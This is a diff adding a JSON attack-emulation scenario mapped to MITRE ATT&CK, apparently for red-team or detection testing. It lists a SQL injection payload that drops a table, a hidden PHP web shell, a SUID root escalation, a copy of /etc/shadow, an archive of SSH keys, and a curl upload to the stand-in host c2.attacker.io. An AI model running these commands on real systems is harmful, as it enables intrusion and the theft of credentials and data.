@@ -1,0 +1,96 @@
+{
+  "scenario_name": "Web Server Compromise and Data Exfiltration",
+  "description": "Attacker exploits a vulnerable public-facing web application to gain initial access, establishes persistence via a web shell, escalates privileges, and exfiltrates sensitive data over an encrypted C2 channel.",
+  "steps": [
+    {
+      "step": 1,
+      "tactic": "Initial Access",
+      "description": "Exploit an unpatched SQL injection vulnerability in a public-facing web application to gain initial foothold on the Linux server.",
+      "technique": "T1190 - Exploit Public-Facing Application",
+      "parameters": {
+        "target_url": "https://target.corp/api/login",
+        "payload": "' OR 1=1; DROP TABLE sessions; --",
+        "vulnerability": "CVE-2023-XXXX (SQL Injection)",
+        "tool": "sqlmap"
+      }
+    },
+    {
+      "step": 2,
+      "tactic": "Persistence",
+      "description": "Upload a PHP web shell to the web root directory to maintain persistent access and remote command execution capability.",
+      "technique": "T1505.003 - Web Shell",
+      "parameters": {
+        "shell_path": "/var/www/html/uploads/.system_cache.php",
+        "upload_method": "multipart form-data via vulnerable file upload endpoint",
+        "shell_content": "<?php system($_GET['cmd']); ?>"
+      }
+    },
+    {
+      "step": 3,
+      "tactic": "Privilege Escalation",
+      "description": "Abuse a SUID binary to escalate from www-data to root by exploiting misconfigured file permissions on a custom admin utility.",
+      "technique": "T1548.001 - Setuid and Setgid",
+      "parameters": {
+        "suid_binary": "/usr/local/bin/admin_tool",
+        "command": "find / -perm -4000 -type f 2>/dev/null",
+        "exploit_command": "/usr/local/bin/admin_tool --exec '/bin/bash -p'"
+      }
+    },
+    {
+      "step": 4,
+      "tactic": "Discovery",
+      "description": "Enumerate the internal network topology, running services, and connected hosts to map lateral movement paths.",
+      "technique": "T1046 - Network Service Discovery",
+      "parameters": {
+        "tool": "nmap",
+        "command": "nmap -sV -p 22,80,443,3306,5432,6379 192.168.1.0/24",
+        "target_subnet": "192.168.1.0/24",
+        "ports_of_interest": [
+          22,
+          3306,
+          5432,
+          6379
+        ]
+      }
+    },
+    {
+      "step": 5,
+      "tactic": "Credential Access",
+      "description": "Dump /etc/shadow to extract hashed credentials for offline cracking and access to other internal systems.",
+      "technique": "T1003.008 - /etc/passwd and /etc/shadow",
+      "parameters": {
+        "command": "cat /etc/shadow > /tmp/.s && cat /etc/passwd >> /tmp/.s",
+        "output_file": "/tmp/.s",
+        "cracking_tool": "hashcat",
+        "hashcat_mode": "1800 (sha512crypt)"
+      }
+    },
+    {
+      "step": 6,
+      "tactic": "Collection",
+      "description": "Locate and archive sensitive database dumps, configuration files, and private keys into a compressed archive for exfiltration.",
+      "technique": "T1560.001 - Archive via Utility",
+      "parameters": {
+        "command": "tar czf /tmp/.cache_data.tgz /etc/*.conf /home/*/.ssh/ /var/backups/*.sql",
+        "archive_path": "/tmp/.cache_data.tgz",
+        "targets": [
+          "/etc/*.conf",
+          "/home/*/.ssh/",
+          "/var/backups/*.sql"
+        ]
+      }
+    },
+    {
+      "step": 7,
+      "tactic": "Exfiltration",
+      "description": "Exfiltrate the compressed archive over the established C2 channel using encrypted HTTPS to blend with normal web traffic.",
+      "technique": "T1041 - Exfiltration Over C2 Channel",
+      "parameters": {
+        "command": "curl -s -X POST -F 'file=@/tmp/.cache_data.tgz' https://c2.attacker.io/upload",
+        "c2_url": "https://c2.attacker.io/upload",
+        "protocol": "HTTPS",
+        "archive": "/tmp/.cache_data.tgz"
+      }
+    }
+  ]
+}
